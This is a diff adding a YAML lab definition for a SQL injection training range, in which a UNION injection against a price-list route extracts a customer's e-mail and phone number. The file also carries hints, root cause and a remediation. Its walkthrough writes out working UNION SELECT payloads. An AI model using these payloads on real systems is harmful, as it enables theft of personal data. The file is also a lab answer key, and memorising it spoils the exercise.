@@ -1,0 +1,73 @@
+# UNI-05 — A customer's record through one text column
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: UNI-05
+order: 10
+title: A customer's record through one text column
+category: union
+difficulty: Intermediate
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Concatenate several values into the single column the page prints as text.
+scenario: The MySQL-backed trade price list formats every column except the SKU as a number. MySQL itself accepts
+  any type in a UNION, but the page's number formatting fails on text — so only one column can carry text.
+objective: Retrieve the e-mail address and phone number of the customer <em>Dana Whitfield</em>.
+application:
+  feature: catalog.price_list
+  feature_name: Trade price list for business customers
+  route: GET /catalog/price-list
+  parameter: category (query string)
+  query_context: String literal in WHERE; only the SKU column is rendered as text
+  verbose_errors: false
+completion:
+  validator: customer_record_rows
+  condition: The price-list query returned both Dana Whitfield's current e-mail address and phone number.
+  evidence: Returned rows are checked for the target customer's current e-mail address and phone number, which are
+    randomised on every reset.
+prerequisites:
+- UNI-01, UNI-02.
+learning_objectives:
+- Pack several values into one column with <code>CONCAT_WS</code>.
+- Tell database behaviour apart from application behaviour.
+accounts: []
+hints:
+- Find the column count, then the text column (as in UNI-02).
+- Customers are in <code>users</code>; look for <code>first_name</code>, <code>last_name</code>, <code>email</code>
+  and <code>phone</code>.
+- <code>CONCAT_WS(':', email, phone)</code> puts two values in one column.
+solution:
+  walkthrough:
+  - text: 'Five columns are returned and only the second is printed as text:'
+    code: /catalog/price-list?category=audio'+UNION+SELECT+NULL,'abc',NULL,NULL,NULL--+-
+  - text: 'Read the record:'
+    code: /catalog/price-list?category=audio'+UNION+SELECT+NULL,CONCAT_WS(':',email,phone),NULL,NULL,NULL+FROM+users+WHERE+last_name='Whitfield'--+-
+  - text: The SKU column shows <code>email:phone</code>. Solved.
+source_to_sink:
+- 'Source: category (query string) — sent to GET /catalog/price-list.'
+- 'Feature: Trade price list for business customers.'
+- While this lab runs in vulnerable mode the shop dispatches to price_list_mysql(); otherwise the parameterised
+  price_list() runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE; only the SKU column is rendered as
+  text) and executed by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The price-list query returned both Dana Whitfield''s current e-mail address and phone number.'
+root_cause: The application builds its SQL statement by inserting category directly into the query text, so quotes,
+  comments and keywords in the input change the statement's structure instead of being treated as data.
+remediation: 'Keep the SQL text fixed and pass every value as a driver parameter (%s placeholders), as price_list()
+  does. Defence in depth: a least-privilege database account per application, statement timeouts and generic error
+  pages.'
+engine_notes: Unlike PostgreSQL, MySQL converts types in a UNION. The restriction here comes from the application's
+  number formatting, which is typical of real templates.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-UNI-05
+  vulnerable: nexamart.storefront.vulnerable.catalog.price_list_mysql
+  secure: nexamart.storefront.repositories.catalog.price_list
+regression_test: tests/test_labs.py::x_uni05
